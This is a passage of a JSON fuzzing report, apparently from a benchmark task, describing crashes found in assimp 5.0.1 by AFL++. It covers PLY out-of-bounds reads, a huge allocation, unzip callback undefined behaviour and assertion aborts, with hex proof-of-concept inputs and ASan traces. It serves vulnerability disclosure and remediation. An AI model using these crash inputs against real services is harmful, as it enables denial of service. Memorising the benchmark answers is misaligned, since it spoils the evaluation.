@@ -1,0 +1,408 @@
+{
+ "schema_version": 2,
+ "task_id": "<system>e2e_arvo_24465",
+ "project": "assimp (Open Asset Import Library) 5.0.1",
+ "backend": "afl++ (AFL++ 4.34a PCGUARD + ASAN + UBSAN)",
+ "fuzz_target_binary": "build/assimp_fuzzer (harness.c == the official fuzz/assimp_fuzzer.cc reused verbatim -> Assimp::Importer::ReadFileFromMemory)",
+ "replay_env_note": "Docker vul/fix images missing; all 71 crashes independently reproduced with a locally ASAN+UBSAN-built assimp_fuzzer, ASAN_OPTIONS=abort_on_error=1:detect_leaks=0:symbolize=1:handle_sigill=1, reproduction logs verify/replay_all/*.log.",
+ "ground_truth_note_en": "V1 (vuln-1) matches the E2E ground truth oss-fuzz issue 24465 (IOStreamBuffer::getNextLine OOB read during PLY text parsing); the rest are independent findings (11 confirmed_vul + 1 ub_issue).",
+ "vulnerabilities": [
+  {
+   "id": "vuln-1",
+   "title_en": "PLY header parsing: heap out-of-bounds read (1 byte) in IOStreamBuffer::getNextLine (matches ground-truth oss-fuzz 24465)",
+   "severity": "high",
+   "type": "heap-buffer-overflow",
+   "sanitizer": "AddressSanitizer",
+   "location": "include/assimp/IOStreamBuffer.h:293/307 in IOStreamBuffer<char>::getNextLine (via PLYImporter::InternReadFile -> PLY::DOM::ParseHeader)",
+   "cwe": "CWE-125",
+   "root_cause_en": "The PLY importer reads its header line-by-line through a fixed 1 MB IOStreamBuffer<char> (constructed at PlyLoader.cpp:163; open() shrinks the logical cache to the file size). getNextLine lacks cache-block-end / EOF boundary guards: when the header's last line is not separated from 'end_header' by a newline, or a header line runs past the logical end of the file, m_cachePos advances until it passes the end of the underlying cache vector (ASan shows the access exactly 0 bytes past a 1,048,576-byte region) and IsLineEnd(m_cache[m_cachePos]) at IOStreamBuffer.h:293/307 performs a 1-byte out-of-bounds READ. This is the assimp 5.0.1 bug later fixed for oss-fuzz issue 24465, reached here through the PLY importer.",
+   "impact_en": "A single crafted PLY file lets an attacker crash the parsing process via an ASan abort (denial of service). The 1 out-of-bounds byte can be copied into the line buffer and take part in subsequent PLY header token matching, causing observable parsing differences (a marginal 1-byte heap content disclosure). There is no evidence this directly escalates to code execution; primary impact is DoS with weak information leakage.",
+   "remediation_en": "Guard every cache access in getNextLine/getNextDataLine: when readNextBlock() returns false (EOF), return false immediately instead of dereferencing m_cache again, and never let the line index / m_cachePos run past the current block boundary when continuing across blocks. This matches the upstream fix for oss-fuzz 24465; add regression tests for PLY/OBJ inputs whose final header line has no trailing newline.",
+   "exploitation_en": "Attack scenario: any service that parses untrusted 3D files (asset pipelines, 3D viewers, converter services) can be DoSed with a single file.\nSteps:\n 1) Craft a PLY header whose `end_header` line is glued to the preceding property line without a newline     (this POC: `...vertex_indices4end_header`);\n 2) ReadFileFromMemory signature-sniffs the buffer and selects the PLY importer; ParseHeader loops over     getNextLine;\n 3) Because `end_header` is never matched, line reading runs past the logical end of file and getNextLine     reads 1 byte past the 1 MB cache at IOStreamBuffer.h:293 -> ASan heap-buffer-overflow, abort (rc=134).\nExploit code: the embedded POC (vuln-1 trigger 1) is the complete triggering input; run `./assimp_fuzzer poc_v1.ply` to reproduce.\nHonest assessment: this is a 1-byte OOB read; it directly yields only a crash and negligible infoleak side-channel, no standalone RCE. Real-world rating: denial of service.",
+   "trigger_paths": [
+    {
+     "path_name_en": "PLY binary header with glued end_header (206B representative, mutation of cube.ply)",
+     "poc_hex": "706c790a666f726d61742062696e6172795f6c69312e300a656c656d656e742076657274657820330a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656c656d656e74206661636520310a70726f7065727479206c69737420756368617220696e74207665727465785f696e646963657334656e645f6865616465720a0000000000000000000000000000803f0000000000000000000000000000803f0000000003000000000100000002000000",
+     "poc_file": "id:000006,sig:06,src:000008,time:1291,execs:2510,op:quick,pos:145",
+     "terminal_output": "Reading 206 bytes from afl_crashes/id:000006,sig:06,src:000008,time:1291,execs:2510,op:quick,pos:145\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\n=================================================================\n==144759==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x7bb8d82c2800 at pc 0x5567f5a6705f bp 0x7ffe452d6970 sp 0x7ffe452d6968\nREAD of size 1 at 0x7bb8d82c2800 thread T0\n    #0 0x5567f5a6705e in Assimp::IOStreamBuffer<char>::getNextLine(std::vector<char, std::allocator<char> >&) /src/assimp/include/assimp/IOStreamBuffer.h:293:19\n    #1 0x5567f5a83ef9 in Assimp::PLY::DOM::ParseHeader(Assimp::IOStreamBuffer<char>&, std::vector<char, std::allocator<char> >&, bool) /src/assimp/code/AssetLib/Ply/PlyParser.cpp:427:26\n    #2 0x5567f5a896ba in Assimp::PLY::DOM::ParseInstanceBinary(...) /src/assimp/code/AssetLib/Ply/PlyParser.cpp:497:19\n    #3 0x5567f5a62583 in Assimp::PLYImporter::InternReadFile(...) /src/assimp/code/AssetLib/Ply/PlyLoader.cpp:206:18\n    #4 0x5567f69710e0 in Assimp::BaseImporter::ReadFile(...) /src/assimp/code/Common/BaseImporter.cpp:111:9\n    #5 0x5567f52407e1 in Assimp::Importer::ReadFile(char const*, unsigned int) /src/assimp/code/Common/Importer.cpp:675:30\n    #6 0x5567f523ca9d in Assimp::Importer::ReadFileFromMemory(void const*, unsigned long, unsigned int, char const*) /src/assimp/code/Common/Importer.cpp:512:5\n    #7 0x5567f5149ccc in LLVMFuzzerTestOneInput /src/harness.c:35:31\n0x7bb8d82c2800 is located 0 bytes after 1048576-byte region [0x7bb8d81c2800,0x7bb8d82c2800)\nallocated by thread T0 here:\n    #6 0x5567f5a61e27 in Assimp::IOStreamBuffer<char>::IOStreamBuffer(unsigned long) /src/assimp/include/assimp/IOStreamBuffer.h:139:13\n    #7 0x5567f5a61e27 in Assimp::PLYImporter::InternReadFile(...) /src/assimp/code/AssetLib/Ply/PlyLoader.cpp:163:26\nSUMMARY: AddressSanitizer: heap-buffer-overflow /src/assimp/include/assimp/IOStreamBuffer.h:293:19 in Assimp::IOStreamBuffer<char>::getNextLine(std::vector<char, std::allocator<char> >&)\n==144759==ABORTING",
+     "exit_code": 134
+    },
+    {
+     "path_name_en": "PLY ASCII header with mangled end_header (134B, src:000007)",
+     "poc_hex": "706c790a666f726d617420617363696920312e300a636f6d6d6565720a302e3020302e3020302e300a590a656c656d656e742076657274657820310a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656e645fe80300006e742056756c6e50696c6f7420504c",
+     "poc_file": "id:000004,sig:06,src:000007,time:72484,execs:23762,op:havoc,rep:2",
+     "terminal_output": "Reading 134 bytes from afl_crashes/id:000004,sig:06,src:000007,time:72484,execs:23762,op:havoc,rep:2\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\nInfo,  T0: Import root directory is './'\n=================================================================\n==144701==ERROR: AddressSanitizer: heap-buffer-overflow on address 0x7bce52ec2800 at pc 0x55fc11cf005f bp 0x7ffd8a9e9590 sp 0x7ffd8a9e9588\nREAD of size 1 at 0x7bce52ec2800 thread T0\n    #0 0x55fc11cf005e in Assimp::IOStreamBuffer<char>::getNextLine(std::vector<char, std::allocator<char> >&) /src/assimp/include/assimp/IOStreamBuffer.h:293:19\n    #1 0x55fc11d0cef9 in Assimp::PLY::DOM::ParseHeader(...) /src/assimp/code/AssetLib/Ply/PlyParser.cpp:427:26\n    #2 0x55fc11d13ae2 in Assimp::PLY::DOM::ParseInstance(...) /src/assimp/code/AssetLib/Ply/PlyParser.cpp:528:19\n    #3 0x55fc11ceb95a in Assimp::PLYImporter::InternReadFile(...) /src/assimp/code/AssetLib/Ply/PlyLoader.cpp:192:18\n0x7bce52ec2800 is located 0 bytes after 1048576-byte region [0x7bce52dc2800,0x7bce52ec2800)\nallocated by thread T0 here:\n    #6 0x55fc11ceae27 in Assimp::IOStreamBuffer<char>::IOStreamBuffer(unsigned long) /src/assimp/include/assimp/IOStreamBuffer.h:139:13\n    #7 0x55fc11ceae27 in Assimp::PLYImporter::InternReadFile(...) /src/assimp/code/AssetLib/Ply/PlyLoader.cpp:163:26\nSUMMARY: AddressSanitizer: heap-buffer-overflow /src/assimp/include/assimp/IOStreamBuffer.h:293:19 in Assimp::IOStreamBuffer<char>::getNextLine(std::vector<char, std::allocator<char> >&)\n==144701==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000002,sig:06,src:000000,time:34356,execs:7010,op:havoc,rep:7",
+    "id:000003,sig:06,src:000000,time:41547,execs:7654,op:havoc,rep:7",
+    "id:000004,sig:06,src:000007,time:72484,execs:23762,op:havoc,rep:2",
+    "id:000006,sig:06,src:000008,time:1291,execs:2510,op:quick,pos:145",
+    "id:000007,sig:06,src:000008,time:2116,execs:2523,op:quick,pos:156",
+    "id:000019,sig:06,src:000008,time:14486,execs:8532,op:ext_UO,pos:106",
+    "id:000020,sig:06,src:000008,time:15077,execs:8707,op:ext_UO,pos:121",
+    "id:000021,sig:06,src:000008,time:15734,execs:8888,op:ext_UO,pos:127",
+    "id:000025,sig:06,src:000008,time:35218,execs:14716,op:havoc,rep:5",
+    "id:000026,sig:06,src:000008,time:37129,execs:14807,op:havoc,rep:6",
+    "id:000027,sig:06,src:000008,time:37704,execs:14870,op:havoc,rep:8",
+    "id:000028,sig:06,src:000008,time:40888,execs:15050,op:havoc,rep:7",
+    "id:000029,sig:06,src:000008,time:41690,execs:15150,op:havoc,rep:5",
+    "id:000030,sig:06,src:000008,time:42073,execs:15173,op:havoc,rep:7",
+    "id:000031,sig:06,src:000008,time:43473,execs:15184,op:havoc,rep:6",
+    "id:000032,sig:06,src:000008,time:44856,execs:15342,op:havoc,rep:7",
+    "id:000033,sig:06,src:000008,time:47469,execs:15723,op:havoc,rep:2",
+    "id:000035,sig:06,src:000008,time:48176,execs:15824,op:havoc,rep:5",
+    "id:000036,sig:06,src:000008,time:49333,execs:15985,op:havoc,rep:6",
+    "id:000037,sig:06,src:000008,time:50339,execs:16098,op:havoc,rep:7",
+    "id:000039,sig:06,src:000008,time:51456,execs:16256,op:havoc,rep:6",
+    "id:000040,sig:06,src:000008,time:54548,execs:16539,op:havoc,rep:4",
+    "id:000043,sig:06,src:000008,time:66049,execs:18369,op:havoc,rep:7",
+    "id:000045,sig:06,src:000008,time:72196,execs:19132,op:havoc,rep:5",
+    "id:000047,sig:06,src:000008,time:77067,execs:19751,op:havoc,rep:8",
+    "id:000048,sig:06,src:000008,time:77650,execs:19797,op:havoc,rep:8"
+   ],
+   "related_crash_count": 26,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-2",
+   "title_en": "ZIP/3MF/Collada sniffing path calls IOSystem2Unzip callbacks through a function pointer with mismatched signature (UBSan function trap)",
+   "severity": "medium",
+   "type": "function_call_with_mismatched_signature",
+   "sanitizer": "UndefinedBehaviorSanitizer",
+   "location": "code/Common/ZipArchiveIOSystem.cpp IOSystem2Unzip::seek/read/write callback -> contrib/unzip/ioapi.c call_zseek64 / unzip.c:271 unzSearchCentralDir",
+   "cwe": "CWE-843",
+   "root_cause_en": "Assimp casts its C++ static member callbacks (e.g. IOSystem2Unzip::seek(voidpf,voidpf,uLong,int), declared lines 66-73) into contrib/unzip's zlib_filefunc_def table via C-style casts ((seek_file_func)seek, ZipArchiveIOSystem.cpp:150). unzip then calls them through the function pointer (ioapi.c call_zseek64 -> unzip.c:271 unzSearchCentralDir) with zlib's expected signature/calling convention. The type mismatch hidden by the C cast is caught by the UBSan function sanitizer at the call site: `Function called with mismatched signature` -> __clang_trap_msg -> SIGILL, aborting the process. It is reachable from D3MFImporter::CanRead (ZipArchiveIOSystem::isZipArchive:529) and Collada zip sniffing/parsing paths.",
+   "impact_en": "Real C undefined behaviour: arguments are interpreted with the wrong type/width, which can cause stack-argument misalignment, logic bypasses and instability; here it aborts with SIGILL (DoS). Not a direct memory-safety violation but a genuine defect, classified as a UBSan ub_issue.",
+   "remediation_en": "Remove the function-pointer type punning: provide callbacks whose signature exactly matches the zlib typedef (use the zlib_filefunc64_def / zseek64_file family where the offset width differs), or add an adaptor layer that never narrows/widens parameters; keep -fsanitize=function builds as a regression test.",
+   "exploitation_en": "Attack scenario: the D3MF/Collada importers call unzOpen2 on arbitrary input during sniffing (they open the candidate file as a zip), so any non-zip file supplied by an attacker reaches this UB path.\nSteps: 1) feed an input whose header makes D3MF/Collada sniffing select the zip path (the representative starts with a mangled PLY line and 'cii 1.0' / a COLLADA namespace); 2) Importer::ReadFile content sniffing -> D3MFImporter::CanRead / ColladaParser -> isZipArchive -> unzOpen2; 3) unzSearchCentralDir calls call_zseek64 through the cast function pointer -> UBSan trap (SIGILL) -> abort.\nHonest assessment: with UBSan enabled it crashes deterministically; in a release build without UBSan the mismatched call mostly yields wrong seek behaviour / zip-open failure, not reliable memory corruption. Main impact: DoS and cross-build instability.",
+   "trigger_paths": [
+    {
+     "path_name_en": "D3MF/zip sniffing trigger (175B representative)",
+     "poc_hex": "706c747920666c6f617420797920666c6f6174200a70726f70657279e8666f08080808080808080808080808080808726d617420004063696920312e300a636f6d6d656e742072756c6e50696c6f74313131317fff3131313131313131313131313131310a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656e645f6865616465720a302e3020302e3020302e300a",
+     "poc_file": "id:000000,sig:04,src:000000,time:15522,execs:6068,op:havoc,rep:8",
+     "terminal_output": "Reading 175 bytes from afl_crashes/id:000000,sig:04,src:000000,time:15522,execs:6068,op:havoc,rep:8\nInfo,  T0: Load $$$___magic___$$$.\nAddressSanitizer:DEADLYSIGNAL\n=================================================================\n==144537==ERROR: AddressSanitizer: ILL on unknown address 0x55b5005dc6b7 (pc 0x55b5005dc6b7 bp 0x7ffea343a150 sp 0x7ffea343a140 T0)\n    #0 0x55b5005dc6b7 in __clang_trap_msg$Undefined Behavior Sanitizer$Function called with mismatched signature /src/assimp/contrib/unzip/ioapi.c\n    #1 0x55b5005dc6b7 in call_zseek64 /src/assimp/contrib/unzip/ioapi.c\n    #2 0x55b50023ec8e in unzSearchCentralDir /src/assimp/contrib/unzip/unzip.c:271:9\n    #3 0x55b50023ec8e in unzOpenInternal /src/assimp/contrib/unzip/unzip.c:384:19\n    #4 0x55b50023e8d3 in unzOpen2 /src/assimp/contrib/unzip/unzip.c:516:16\n    #5 0x55b50034f49c in Assimp::ZipArchiveIOSystem::Implement::Implement(...) /src/assimp/code/Common/ZipArchiveIOSystem.cpp:349:23\n    #6 0x55b500354b91 in Assimp::ZipArchiveIOSystem::isZipArchive(...) /src/assimp/code/Common/ZipArchiveIOSystem.cpp:529:15\n    #7 0x55b5001bb6b4 in Assimp::D3MFImporter::CanRead(...) /src/assimp/code/AssetLib/3MF/D3MFImporter.cpp:103:14\nAddressSanitizer can not provide additional info.\nSUMMARY: AddressSanitizer: ILL /src/assimp/contrib/unzip/ioapi.c in __clang_trap_msg$Undefined Behavior Sanitizer$Function called with mismatched signature\n==144537==ABORTING",
+     "exit_code": 134
+    },
+    {
+     "path_name_en": "COLLADA-namespace text reaching zip sniffing via D3MFImporter::CanRead (134B variant)",
+     "poc_hex": "687474703a2f2f7777772e636f6c6c6164612e6f72672f323030352f31312f434f4c4c414441536368656d616c656d656e742076657274657820310a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656e645f6865616465720a302e3020302e3020302e300a",
+     "poc_file": "id:000001,sig:04,src:000007,time:8867,execs:6528,op:ext_UO,pos:0",
+     "terminal_output": "Reading 134 bytes from afl_crashes/id:000001,sig:04,src:000007,time:8867,execs:6528,op:ext_UO,pos:0\nInfo,  T0: Load $$$___magic___$$$.\nAddressSanitizer:DEADLYSIGNAL\n=================================================================\n==144585==ERROR: AddressSanitizer: ILL on unknown address 0x55dedcc146b7 (pc 0x55dedcc146b7 bp 0x7ffc17f5e0f0 sp 0x7ffc17f5e0e0 T0)\n    #0 0x55dedcc146b7 in __clang_trap_msg$Undefined Behavior Sanitizer$Function called with mismatched signature /src/assimp/contrib/unzip/ioapi.c\n    #1 0x55dedcc146b7 in call_zseek64 /src/assimp/contrib/unzip/ioapi.c\n    #2 0x55dedc876c8e in unzSearchCentralDir /src/assimp/contrib/unzip/unzip.c:271:9\n    #3 0x55dedc876c8e in unzOpenInternal /src/assimp/contrib/unzip/unzip.c:384:19\n    #4 0x55dedc8768d3 in unzOpen2 /src/assimp/contrib/unzip/unzip.c:516:16\n    #5 0x55dedc98749c in Assimp::ZipArchiveIOSystem::Implement::Implement(...) /src/assimp/code/Common/ZipArchiveIOSystem.cpp:349:23\n    #6 0x55dedc98cb91 in Assimp::ZipArchiveIOSystem::isZipArchive(...) /src/assimp/code/Common/ZipArchiveIOSystem.cpp:529:15\n    #8 0x55dedc7f36b4 in Assimp::D3MFImporter::CanRead(...) /src/assimp/code/AssetLib/3MF/D3MFImporter.cpp:103:14\nAddressSanitizer can not provide additional info.\nSUMMARY: AddressSanitizer: ILL /src/assimp/contrib/unzip/ioapi.c in __clang_trap_msg$Undefined Behavior Sanitizer$Function called with mismatched signature\n==144585==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000000,sig:04,src:000000,time:15522,execs:6068,op:havoc,rep:8",
+    "id:000000,sig:04,src:000008,time:470,execs:2287,op:quick,pos:0",
+    "id:000001,sig:04,src:000000,time:15552,execs:6073,op:havoc,rep:7",
+    "id:000001,sig:04,src:000007,time:8867,execs:6528,op:ext_UO,pos:0",
+    "id:000001,sig:04,src:000009,time:3079,execs:12123,op:ext_UO,pos:0",
+    "id:000003,sig:04,src:000007,time:37492,execs:18345,op:havoc,rep:2",
+    "id:000004,sig:04,src:000009,time:3191,execs:12377,op:ext_UO,pos:1",
+    "id:000005,sig:04,src:000009,time:6511,execs:21331,op:ext_UI,pos:81",
+    "id:000006,sig:04,src:000011,time:38166,execs:76901,op:quick,pos:2",
+    "id:000023,sig:04,src:000008,time:20537,execs:11008,op:ext_UI,pos:23",
+    "id:000024,sig:04,src:000008,time:21216,execs:11234,op:ext_UI,pos:32"
+   ],
+   "related_crash_count": 11,
+   "verify_status": "ub_issue"
+  },
+  {
+   "id": "vuln-3",
+   "title_en": "M3D input triggers RemoveRedundantMaterials ai_assert(iNewNum>0) failure -> abort (debug-build DoS)",
+   "severity": "low",
+   "type": "assert_failure_abort",
+   "sanitizer": "None (ai_assert / debug assertion)",
+   "location": "code/PostProcessing/RemoveRedundantMaterials.cpp:175 ai_assert(iNewNum > 0)",
+   "cwe": "CWE-617",
+   "root_cause_en": "The M3D ('3dmo') importer can produce a scene that contains materials but no mesh references them; when RemoveRedundantMatsProcess removes all unreferenced materials, iNewNum stays 0 and ai_assert(iNewNum>0) at RemoveRedundantMaterials.cpp:175 fails and aborts. ai_assert is only compiled when ASSIMP_BUILD_DEBUG is defined (this fuzz binary is a debug build); it compiles away in release builds.",
+   "impact_en": "Only debug/fuzz builds can be DoSed with a single file (SIGABRT); in release builds ai_assert is a no-op, so there is no runtime impact. Not a memory-safety vulnerability.",
+   "remediation_en": "Replace the input-influenced assertion with explicit error handling: if iNewNum==0, fail gracefully or skip the material rebuild instead of asserting; never use ai_assert to validate untrusted input.",
+   "exploitation_en": "An attacker supplies an M3D file starting with the '3dmo' magic (the POC also embeds FBX-style blocks so materials exist without mesh references); after import the post-processing pipeline hits the assertion and aborts. See the POC command for the trigger. Honest assessment: affects debug builds only, low-severity DoS.",
+   "trigger_paths": [
+    {
+     "path_name_en": "M3D scene with unreferenced materials (258B representative)",
+     "poc_hex": "33646d6f617261204642582042696e6172792020001a00e81c000063000000000000000000000012464258486561646572457874656e73696f6e5600000001000000050000000a46425856657273696f6e49e81c000000000000000000000000000000b60000000000000000000000074f626a65637473a90000000300000020000000054d6f64656c4ce8030000000000005308000000526f6f744e6f646553050000004d6f64656c000000000000000000000000000201000000000000000000000b436f6e6e656374696f6e73f50000000300000019000000014353020000004f4f4ce8030000000000004c000000000000000000000000000000000000000000",
+     "poc_file": "id:000000,sig:06,src:000009,time:2999,execs:11954,op:ext_UO,pos:0",
+     "terminal_output": "Reading 258 bytes from afl_crashes/id:000000,sig:06,src:000009,time:2999,execs:11954,op:ext_UO,pos:0\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Model 3D Importer.\nInfo,  T0: Import root directory is './'\nInfo,  T0: Entering post processing pipeline\nai_assert failure in /src/assimp/code/PostProcessing/RemoveRedundantMaterials.cpp(175): iNewNum > 0",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000000,sig:06,src:000007,time:8727,execs:6362,op:ext_UO,pos:0",
+    "id:000000,sig:06,src:000009,time:2999,execs:11954,op:ext_UO,pos:0",
+    "id:000002,sig:06,src:000007,time:17422,execs:11695,op:ext_UI,pos:0"
+   ],
+   "related_crash_count": 3,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-4",
+   "title_en": "PLY 'element vertex' count unbounded -> ~44.9 GB allocation -> OOM DoS",
+   "severity": "medium",
+   "type": "out_of_memory_oversized_allocation",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/AssetLib/Ply/PlyLoader.cpp:459 in PLYImporter::LoadVertex (new aiVector3D[mNumVertices])",
+   "cwe": "CWE-789",
+   "root_cause_en": "The count N in the PLY header `element vertex N` is parsed from text and used directly as the array size (PlyLoader.cpp:459 new aiVector3D[mGeneratedMesh->mNumVertices]) without any upper-bound or file-size consistency check. In the POC N is huge (decimal 111111111111; after parsing still yields a 0xa70dc1554 ≈ 44.9 GB request), which the ASan allocator rejects and aborts.",
+   "impact_en": "A single 134-byte PLY file makes the process request ~44.9 GB of heap and abort: an unauthenticated resource-exhaustion DoS, usable in upload/URL-fetch pipelines to amplify.",
+   "remediation_en": "Validate element counts after parsing: N*per-element-size must not substantially exceed the remaining file size, and enforce a hard cap (compare against the IOStreamBuffer file size); raise DeadlyImportError instead of allocating.",
+   "exploitation_en": "Attack scenario: upload / auto-parsing services. Exploit: craft a PLY ASCII header `element vertex 111111111111` (embedded POC) -> ParseInstance -> ParseElementInstanceLists -> LoadVertex does new[] with the huge count -> ASan out-of-memory abort. Honest assessment: pure resource-exhaustion DoS, no memory corruption, no RCE; a single request can exhaust the target's memory budget.",
+   "trigger_paths": [
+    {
+     "path_name_en": "PLY ASCII huge element vertex (134B)",
+     "poc_hex": "706c790a666f726d617420617363696920312e300a636f6d6d656e742056756c6e50696c6f7420504c590a656c656d656e7420766572746578203131313131313131313131316c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656e645f6865616465720a302e3020302e3020302e300a",
+     "poc_file": "id:000005,sig:06,src:000007,time:75681,execs:24303,op:havoc,rep:1",
+     "terminal_output": "Reading 134 bytes from afl_crashes/id:000005,sig:06,src:000007,time:75681,execs:24303,op:havoc,rep:1\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\n=================================================================\n==144730==ERROR: AddressSanitizer: out of memory: allocator is trying to allocate 0xa70dc1554 bytes\n    #0 0x55ac9765b92d in operator new[](unsigned long) .../asan_new_delete.cpp:111:37\n    #1 0x55ac97f8391d in Assimp::PLYImporter::LoadVertex(...) /src/assimp/code/AssetLib/Ply/PlyLoader.cpp:459:41\n    #2 0x55ac97f99764 in Assimp::PLY::ElementInstanceList::ParseInstanceList(...) /src/assimp/code/AssetLib/Ply/PlyParser.cpp:574:29\n    #3 0x55ac97f988f1 in Assimp::PLY::DOM::ParseElementInstanceLists(...) /src/assimp/code/AssetLib/Ply/PlyParser.cpp\n    #4 0x55ac97f9db47 in Assimp::PLY::DOM::ParseInstance(...) /src/assimp/code/AssetLib/Ply/PlyParser.cpp:535:19\n    #5 0x55ac97f7595a in Assimp::PLYImporter::InternReadFile(...) /src/assimp/code/AssetLib/Ply/PlyLoader.cpp:192:18\n==144730==HINT: if you don't care about these errors you may set allocator_may_return_null=1\nSUMMARY: AddressSanitizer: out-of-memory /src/assimp/code/AssetLib/Ply/PlyLoader.cpp:459:41 in Assimp::PLYImporter::LoadVertex(...)\n==144730==ABORTING",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000005,sig:06,src:000007,time:75681,execs:24303,op:havoc,rep:1"
+   ],
+   "related_crash_count": 1,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-5",
+   "title_en": "Malformed PLY mesh triggers TriangulateProcess ai_assert(numOut==mNumFaces) failure -> abort (debug-build DoS)",
+   "severity": "low",
+   "type": "assert_failure_abort",
+   "sanitizer": "None (ai_assert / debug assertion)",
+   "location": "code/PostProcessing/TriangulateProcess.cpp:244 ai_assert(numOut == pMesh -> mNumFaces)",
+   "cwe": "CWE-617",
+   "root_cause_en": "PLY faces whose vertex indices disagree with the declared vertex count yield an invalid mesh; when TriangulateProcess::TriangulateMesh finishes, the number of output faces differs from pMesh->mNumFaces, so ai_assert(numOut==pMesh->mNumFaces) at TriangulateProcess.cpp:244 fails and aborts. Only active in ASSIMP_BUILD_DEBUG builds.",
+   "impact_en": "18 variants trigger it reliably; only debug/fuzz builds are affected (SIGABRT), no effect on release. The same root cause family (unvalidated face indices) shows up as the real OOB reads/writes V6/V10/V11/V12 in release builds.",
+   "remediation_en": "Validate in the importer that every face vertex index is < the vertex count (reject invalid meshes), and demote this ai_assert to recoverable error handling.",
+   "exploitation_en": "An attacker supplies a one-byte-mutated cube.ply (206B) whose face indices exceed the 3 vertices; triangulation then fails its assertion and aborts. Honest assessment: low-severity DoS on debug builds; the same input family yields the OOB reads/writes V6/V10/V11/V12 on release builds (see those entries).",
+   "trigger_paths": [
+    {
+     "path_name_en": "PLY binary face-index OOB variant (206B representative)",
+     "poc_hex": "706c790a666f726d61742062696e6172795f6c69312e300a656c656d656e742076657274657820337a70726f706572747920666c6f617420780a70726f706572747920666c6f617420790a70726f706572747920666c6f6174207a0a656c656d656e74206661636520310a70726f7065727479206c69737420756368617220696e74207665727465785f696e64696365730a656e645f6865616465720a0000000000000000000000000000803f0000000000000000000000000000803f0000000003000000000100000002000000",
+     "poc_file": "id:000001,sig:06,src:000008,time:560,execs:2341,op:quick,pos:40",
+     "terminal_output": "Reading 206 bytes from afl_crashes/id:000001,sig:06,src:000008,time:560,execs:2341,op:quick,pos:40\nInfo,  T0: Load $$$___magic___$$$.\nInfo,  T0: Found a matching importer for this file format: Stanford Polygon Library (PLY) Importer.\nInfo,  T0: Entering post processing pipeline\nai_assert failure in /src/assimp/code/PostProcessing/TriangulateProcess.cpp(244): numOut != pMesh->mNumFaces\n(exit code 134 = SIGABRT)",
+     "exit_code": 134
+    }
+   ],
+   "related_crash_files": [
+    "id:000001,sig:06,src:000008,time:560,execs:2341,op:quick,pos:40",
+    "id:000002,sig:06,src:000008,time:621,execs:2372,op:quick,pos:57",
+    "id:000003,sig:06,src:000008,time:627,execs:2373,op:quick,pos:58",
+    "id:000004,sig:06,src:000008,time:677,execs:2382,op:quick,pos:67",
+    "id:000005,sig:06,src:000008,time:761,execs:2402,op:quick,pos:80",
+    "id:000011,sig:06,src:000008,time:4585,execs:3943,op:arith8,pos:157,val:+10",
+    "id:000012,sig:06,src:000008,time:8148,execs:5895,op:int8,pos:73,val:+0",
+    "id:000013,sig:06,src:000008,time:8569,execs:6083,op:int16,pos:73,val:be:+32",
+    "id:000014,sig:06,src:000008,time:11519,execs:7632,op:ext_UO,pos:56",
+    "id:000015,sig:06,src:000008,time:11530,execs:7634,op:ext_UO,pos:56",
+    "id:000016,sig:06,src:000008,time:11536,execs:7635,op:ext_UO,pos:56",
+    "id:000017,sig:06,src:000008,time:12331,execs:7806,op:ext_UO,pos:73",
+    "id:000018,sig:06,src:000008,time:12358,execs:7813,op:ext_UO,pos:73",
+    "id:000034,sig:06,src:000008,time:47786,execs:15806,op:havoc,rep:1",
+    "id:000038,sig:06,src:000008,time:50982,execs:16215,op:havoc,rep:3",
+    "id:000042,sig:06,src:000008,time:60696,execs:17508,op:havoc,rep:2",
+    "id:000050,sig:06,src:000008,time:79055,execs:19990,op:havoc,rep:1",
+    "id:000051,sig:06,src:000008,time:79334,execs:20046,op:havoc,rep:2"
+   ],
+   "related_crash_count": 18,
+   "verify_status": "confirmed_vul"
+  },
+  {
+   "id": "vuln-6",
+   "title_en": "Malformed PLY mesh -> out-of-bounds memcpy SEGV in TriangulateMesh (memory corruption)",
+   "severity": "high",
+   "type": "segv_on_memcpy",
+   "sanitizer": "AddressSanitizer",
+   "location": "code/PostProcessing/TriangulateProcess.cpp:384 TriangulateMesh -> memcpy",
+   "cwe": "CWE-787",
+   "root_cause_en": "The PLY importer does not bound-check face vertex indices (a face may reference non-existent vertices); the resulting invalid polygon reaches TriangulateProcess::TriangulateMesh, which copies vertex data using out-of-range indices during polygon fan/ear-cutting, and the memcpy at TriangulateProcess.cpp:384 accesses an invalid address -> SEGV. ASan reports a READ on an unknown address originating in the memcpy/memmove routine.",
+   "impact_en": "Real memory corruption: an OOB source address crashes the process. Under ASan it aborts deterministically; in an unhardened release build the illegal memcpy reads/writes beyond the vertex buffer at an attacker-influenced offset, providing a corruption primitive that could, with heap grooming, lead to further control-flow compromise.",
+   "remediation_en": "(1) Make the PLY importer validate that every face vertex index < mNumVertices; (2) in TriangulateMesh, check idx bounds before touching verts[idx] / temp_verts so the memcpy source/destination can never go OOB.",
